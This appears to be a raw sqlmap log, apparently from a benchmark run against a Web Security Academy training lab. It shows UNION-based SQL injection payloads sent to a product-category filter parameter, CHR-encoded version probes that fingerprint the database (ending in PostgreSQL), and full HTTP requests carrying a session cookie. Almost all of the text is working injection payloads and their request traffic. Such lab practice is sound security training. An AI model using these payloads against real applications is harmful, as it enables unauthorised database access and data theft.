+[13:15:12] [PAYLOAD] Gifts' UNION ALL SELECT NULL,(CHR(113)||CHR(107)||CHR(112)||CHR(112)||CHR(113))||(SELECT (CASE WHEN (VERSION() LIKE (CHR(37)||CHR(71)||CHR(114)||CHR(101)||CHR(101)||CHR(110)||CHR(112)||CHR(108)||CHR(117)||CHR(109)||CHR(37))) THEN (CHR(49)) ELSE (CHR(48)) END))||(CHR(113)||CHR(107)||CHR(113)||CHR(122)||CHR(113))-- gWhk
+[13:15:12] [TRAFFIC OUT] HTTP request [#101]:
+GET /filter?category=Gifts%27%20UNION%20ALL%20SELECT%20NULL%2C%28CHR%28113%29%7C%7CCHR%28107%29%7C%7CCHR%28112%29%7C%7CCHR%28112%29%7C%7CCHR%28113%29%29%7C%7C%28SELECT%20%28CASE%20WHEN%20%28VERSION%28%29%20LIKE%20%28CHR%2837%29%7C%7CCHR%2871%29%7C%7CCHR%28114%29%7C%7CCHR%28101%29%7C%7CCHR%28101%29%7C%7CCHR%28110%29%7C%7CCHR%28112%29%7C%7CCHR%28108%29%7C%7CCHR%28117%29%7C%7CCHR%28109%29%7C%7CCHR%2837%29%29%29%20THEN%20%28CHR%2849%29%29%20ELSE%20%28CHR%2848%29%29%20END%29%29%7C%7C%28CHR%28113%29%7C%7CCHR%28107%29%7C%7CCHR%28113%29%7C%7CCHR%28122%29%7C%7CCHR%28113%29%29--%20gWhk HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a96006d03e91f548037081100c30015.web-security-academy.net/filter
+Cookie: session=fCF79DltWyD1d5PlovcmeIq7wBlx2igf
+Host: 0a96006d03e91f548037081100c30015.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:15:12] [DEBUG] performed 1 query in 0.63 seconds
+[13:15:12] [PAYLOAD] Gifts' UNION ALL SELECT NULL,(CHR(113)||CHR(107)||CHR(112)||CHR(112)||CHR(113))||(SELECT (CASE WHEN (VERSION() LIKE (CHR(37)||CHR(89)||CHR(101)||CHR(108)||CHR(108)||CHR(111)||CHR(119)||CHR(98)||CHR(114)||CHR(105)||CHR(99)||CHR(107)||CHR(37))) THEN (CHR(49)) ELSE (CHR(48)) END))||(CHR(113)||CHR(107)||CHR(113)||CHR(122)||CHR(113))-- UJba
+[13:15:12] [TRAFFIC OUT] HTTP request [#102]:
+GET /filter?category=Gifts%27%20UNION%20ALL%20SELECT%20NULL%2C%28CHR%28113%29%7C%7CCHR%28107%29%7C%7CCHR%28112%29%7C%7CCHR%28112%29%7C%7CCHR%28113%29%29%7C%7C%28SELECT%20%28CASE%20WHEN%20%28VERSION%28%29%20LIKE%20%28CHR%2837%29%7C%7CCHR%2889%29%7C%7CCHR%28101%29%7C%7CCHR%28108%29%7C%7CCHR%28108%29%7C%7CCHR%28111%29%7C%7CCHR%28119%29%7C%7CCHR%2898%29%7C%7CCHR%28114%29%7C%7CCHR%28105%29%7C%7CCHR%2899%29%7C%7CCHR%28107%29%7C%7CCHR%2837%29%29%29%20THEN%20%28CHR%2849%29%29%20ELSE%20%28CHR%2848%29%29%20END%29%29%7C%7C%28CHR%28113%29%7C%7CCHR%28107%29%7C%7CCHR%28113%29%7C%7CCHR%28122%29%7C%7CCHR%28113%29%29--%20UJba HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a96006d03e91f548037081100c30015.web-security-academy.net/filter
+Cookie: session=fCF79DltWyD1d5PlovcmeIq7wBlx2igf
+Host: 0a96006d03e91f548037081100c30015.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:15:13] [DEBUG] performed 1 query in 0.62 seconds
+[13:15:13] [PAYLOAD] Gifts' UNION ALL SELECT NULL,(CHR(113)||CHR(107)||CHR(112)||CHR(112)||CHR(113))||(SELECT (CASE WHEN (VERSION() LIKE (CHR(37)||CHR(69)||CHR(110)||CHR(116)||CHR(101)||CHR(114)||CHR(112)||CHR(114)||CHR(105)||CHR(115)||CHR(101)||CHR(68)||CHR(66)||CHR(37))) THEN (CHR(49)) ELSE (CHR(48)) END))||(CHR(113)||CHR(107)||CHR(113)||CHR(122)||CHR(113))-- ipkN
+[13:15:13] [TRAFFIC OUT] HTTP request [#103]:
+GET /filter?category=Gifts%27%20UNION%20ALL%20SELECT%20NULL%2C%28CHR%28113%29%7C%7CCHR%28107%29%7C%7CCHR%28112%29%7C%7CCHR%28112%29%7C%7CCHR%28113%29%29%7C%7C%28SELECT%20%28CASE%20WHEN%20%28VERSION%28%29%20LIKE%20%28CHR%2837%29%7C%7CCHR%2869%29%7C%7CCHR%28110%29%7C%7CCHR%28116%29%7C%7CCHR%28101%29%7C%7CCHR%28114%29%7C%7CCHR%28112%29%7C%7CCHR%28114%29%7C%7CCHR%28105%29%7C%7CCHR%28115%29%7C%7CCHR%28101%29%7C%7CCHR%2868%29%7C%7CCHR%2866%29%7C%7CCHR%2837%29%29%29%20THEN%20%28CHR%2849%29%29%20ELSE%20%28CHR%2848%29%29%20END%29%29%7C%7C%28CHR%28113%29%7C%7CCHR%28107%29%7C%7CCHR%28113%29%7C%7CCHR%28122%29%7C%7CCHR%28113%29%29--%20ipkN HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a96006d03e91f548037081100c30015.web-security-academy.net/filter
+Cookie: session=fCF79DltWyD1d5PlovcmeIq7wBlx2igf
+Host: 0a96006d03e91f548037081100c30015.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:15:14] [DEBUG] performed 1 query in 0.62 seconds
+[13:15:14] [PAYLOAD] Gifts' UNION ALL SELECT NULL,(CHR(113)||CHR(107)||CHR(112)||CHR(112)||CHR(113))||(SELECT (CASE WHEN (VERSION() LIKE (CHR(37)||CHR(89)||CHR(66)||CHR(45)||CHR(37))) THEN (CHR(49)) ELSE (CHR(48)) END))||(CHR(113)||CHR(107)||CHR(113)||CHR(122)||CHR(113))-- NZtm
+[13:15:14] [TRAFFIC OUT] HTTP request [#104]:
+GET /filter?category=Gifts%27%20UNION%20ALL%20SELECT%20NULL%2C%28CHR%28113%29%7C%7CCHR%28107%29%7C%7CCHR%28112%29%7C%7CCHR%28112%29%7C%7CCHR%28113%29%29%7C%7C%28SELECT%20%28CASE%20WHEN%20%28VERSION%28%29%20LIKE%20%28CHR%2837%29%7C%7CCHR%2889%29%7C%7CCHR%2866%29%7C%7CCHR%2845%29%7C%7CCHR%2837%29%29%29%20THEN%20%28CHR%2849%29%29%20ELSE%20%28CHR%2848%29%29%20END%29%29%7C%7C%28CHR%28113%29%7C%7CCHR%28107%29%7C%7CCHR%28113%29%7C%7CCHR%28122%29%7C%7CCHR%28113%29%29--%20NZtm HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a96006d03e91f548037081100c30015.web-security-academy.net/filter
+Cookie: session=fCF79DltWyD1d5PlovcmeIq7wBlx2igf
+Host: 0a96006d03e91f548037081100c30015.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:15:14] [DEBUG] performed 1 query in 0.62 seconds
+[13:15:14] [PAYLOAD] Gifts' UNION ALL SELECT NULL,(CHR(113)||CHR(107)||CHR(112)||CHR(112)||CHR(113))||(SELECT (CASE WHEN (VERSION() LIKE (CHR(37)||CHR(111)||CHR(112)||CHR(101)||CHR(110)||CHR(71)||CHR(97)||CHR(117)||CHR(115)||CHR(115)||CHR(37))) THEN (CHR(49)) ELSE (CHR(48)) END))||(CHR(113)||CHR(107)||CHR(113)||CHR(122)||CHR(113))-- dpBl
+[13:15:14] [TRAFFIC OUT] HTTP request [#105]:
+GET /filter?category=Gifts%27%20UNION%20ALL%20SELECT%20NULL%2C%28CHR%28113%29%7C%7CCHR%28107%29%7C%7CCHR%28112%29%7C%7CCHR%28112%29%7C%7CCHR%28113%29%29%7C%7C%28SELECT%20%28CASE%20WHEN%20%28VERSION%28%29%20LIKE%20%28CHR%2837%29%7C%7CCHR%28111%29%7C%7CCHR%28112%29%7C%7CCHR%28101%29%7C%7CCHR%28110%29%7C%7CCHR%2871%29%7C%7CCHR%2897%29%7C%7CCHR%28117%29%7C%7CCHR%28115%29%7C%7CCHR%28115%29%7C%7CCHR%2837%29%29%29%20THEN%20%28CHR%2849%29%29%20ELSE%20%28CHR%2848%29%29%20END%29%29%7C%7C%28CHR%28113%29%7C%7CCHR%28107%29%7C%7CCHR%28113%29%7C%7CCHR%28122%29%7C%7CCHR%28113%29%29--%20dpBl HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a96006d03e91f548037081100c30015.web-security-academy.net/filter
+Cookie: session=fCF79DltWyD1d5PlovcmeIq7wBlx2igf
+Host: 0a96006d03e91f548037081100c30015.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:15:15] [DEBUG] performed 1 query in 0.62 seconds
+[13:15:15] [PAYLOAD] Gifts' UNION ALL SELECT NULL,(CHR(113)||CHR(107)||CHR(112)||CHR(112)||CHR(113))||(SELECT (CASE WHEN (AURORA_VERSION() LIKE (CHR(37))) THEN (CHR(49)) ELSE (CHR(48)) END))||(CHR(113)||CHR(107)||CHR(113)||CHR(122)||CHR(113))-- fZpQ
+[13:15:15] [TRAFFIC OUT] HTTP request [#106]:
+GET /filter?category=Gifts%27%20UNION%20ALL%20SELECT%20NULL%2C%28CHR%28113%29%7C%7CCHR%28107%29%7C%7CCHR%28112%29%7C%7CCHR%28112%29%7C%7CCHR%28113%29%29%7C%7C%28SELECT%20%28CASE%20WHEN%20%28AURORA_VERSION%28%29%20LIKE%20%28CHR%2837%29%29%29%20THEN%20%28CHR%2849%29%29%20ELSE%20%28CHR%2848%29%29%20END%29%29%7C%7C%28CHR%28113%29%7C%7CCHR%28107%29%7C%7CCHR%28113%29%7C%7CCHR%28122%29%7C%7CCHR%28113%29%29--%20fZpQ HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a96006d03e91f548037081100c30015.web-security-academy.net/filter
+Cookie: session=fCF79DltWyD1d5PlovcmeIq7wBlx2igf
+Host: 0a96006d03e91f548037081100c30015.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:15:16] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[13:15:16] [DEBUG] performed 1 query in 0.62 seconds
+[13:15:16] [PAYLOAD] Gifts' UNION ALL SELECT NULL,(CHR(113)||CHR(107)||CHR(112)||CHR(112)||CHR(113))||(SELECT (CASE WHEN ([1,2,3][2]=2) THEN (CHR(49)) ELSE (CHR(48)) END))||(CHR(113)||CHR(107)||CHR(113)||CHR(122)||CHR(113))-- uHqv
+[13:15:16] [TRAFFIC OUT] HTTP request [#107]:
+GET /filter?category=Gifts%27%20UNION%20ALL%20SELECT%20NULL%2C%28CHR%28113%29%7C%7CCHR%28107%29%7C%7CCHR%28112%29%7C%7CCHR%28112%29%7C%7CCHR%28113%29%29%7C%7C%28SELECT%20%28CASE%20WHEN%20%28%5B1%2C2%2C3%5D%5B2%5D%3D2%29%20THEN%20%28CHR%2849%29%29%20ELSE%20%28CHR%2848%29%29%20END%29%29%7C%7C%28CHR%28113%29%7C%7CCHR%28107%29%7C%7CCHR%28113%29%7C%7CCHR%28122%29%7C%7CCHR%28113%29%29--%20uHqv HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a96006d03e91f548037081100c30015.web-security-academy.net/filter
+Cookie: session=fCF79DltWyD1d5PlovcmeIq7wBlx2igf
+Host: 0a96006d03e91f548037081100c30015.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:15:16] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[13:15:16] [DEBUG] performed 1 query in 0.62 seconds
+back-end DBMS: PostgreSQL
+[13:15:16] [WARNING] HTTP error codes detected during run:
+500 (Internal Server Error) - 50 times
+[13:15:16] [INFO] you can find results of scanning in multiple targets mode inside the CSV file '/home/sqlmap-bench/.local/share/sqlmap/output/results-11182026_0111pm.csv'
+
+[*] ending @ 13:15:16 /2026-11-18/
+
